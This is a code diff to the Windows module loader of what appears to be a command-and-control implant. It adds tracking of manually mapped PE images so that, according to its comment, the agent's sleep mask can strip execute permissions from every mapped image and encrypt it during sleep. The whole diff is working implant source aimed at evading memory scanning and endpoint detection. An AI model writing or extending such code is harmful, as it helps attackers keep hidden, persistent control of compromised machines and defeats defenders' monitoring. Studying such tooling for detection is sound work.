@@ -20,7 +20,9 @@
 #include <windows.h>
 
 #include "api.h"
+#include "image.h"
 
+#include <stdatomic.h>
 #include <stdlib.h>
 
 #ifdef C2_PE_TRACE
@@ -42,6 +44,66 @@ struct c2_module {
   void *entry;
   int initialized;
 };
+
+/* Live manually mapped PE images. The Windows sleep mask collects these in
+ * addition to the agent image so every executable allocation loses RX and is
+ * encrypted during sleep. */
+#define C2_WIN_MAX_MODULES 8u
+
+static uintptr_t g_module_bases[C2_WIN_MAX_MODULES];
+static size_t g_module_count;
+static atomic_flag g_module_lock = ATOMIC_FLAG_INIT;
+
+static void module_lock(void) {
+  while (
+      atomic_flag_test_and_set_explicit(&g_module_lock, memory_order_acquire))
+    ;
+}
+
+static void module_unlock(void) {
+  atomic_flag_clear_explicit(&g_module_lock, memory_order_release);
+}
+
+static int module_track(uintptr_t base) {
+  if (base == 0)
+    return -1;
+  module_lock();
+  int rc = -1;
+  if (g_module_count < C2_WIN_MAX_MODULES) {
+    g_module_bases[g_module_count++] = base;
+    rc = 0;
+  }
+  module_unlock();
+  return rc;
+}
+
+static void module_untrack(uintptr_t base) {
+  if (base == 0)
+    return;
+  module_lock();
+  for (size_t i = 0; i < g_module_count; i++) {
+    if (g_module_bases[i] != base)
+      continue;
+    g_module_bases[i] = g_module_bases[g_module_count - 1];
+    g_module_count--;
+    break;
+  }
+  module_unlock();
+}
+
+int c2_win_module_bases(uintptr_t *out, size_t cap, size_t *count) {
+  if (out == NULL || count == NULL)
+    return -1;
+  module_lock();
+  size_t n = g_module_count;
+  int rc = n <= cap ? 0 : -1;
+  if (rc == 0)
+    for (size_t i = 0; i < n; i++)
+      out[i] = g_module_bases[i];
+  module_unlock();
+  *count = n;
+  return rc;
+}
 
 static int rva_ok(size_t image_size, DWORD rva, size_t len) {
   return (size_t)rva <= image_size && len <= image_size - (size_t)rva;
@@ -466,6 +528,11 @@ c2_module *c2_module_map(const uint8_t *image, size_t len, char *err,
     c2_err_set(err, (int)err_cap, "cannot map image");
     return NULL;
   }
+  if (module_track((uintptr_t)m->base) != 0) {
+    c2_module_free(m);
+    c2_err_set(err, (int)err_cap, "too many mapped images");
+    return NULL;
+  }
   PE_TRACE("pe: mapped base=%p\n", (void *)m->base);
   if (!apply_relocations(m, nt)) {
     c2_module_free(m);
@@ -602,6 +669,7 @@ void *c2_module_sym(const c2_module *m, const char *name) {
 void c2_module_free(c2_module *m) {
   if (m == NULL)
     return;
+  module_untrack((uintptr_t)m->base);
   if (m->initialized && m->entry != NULL) {
     typedef BOOL(WINAPI * dll_main_fn)(HINSTANCE, DWORD, LPVOID);
     ((dll_main_fn)m->entry)((HINSTANCE)m->base, DLL_PROCESS_DETACH, NULL);
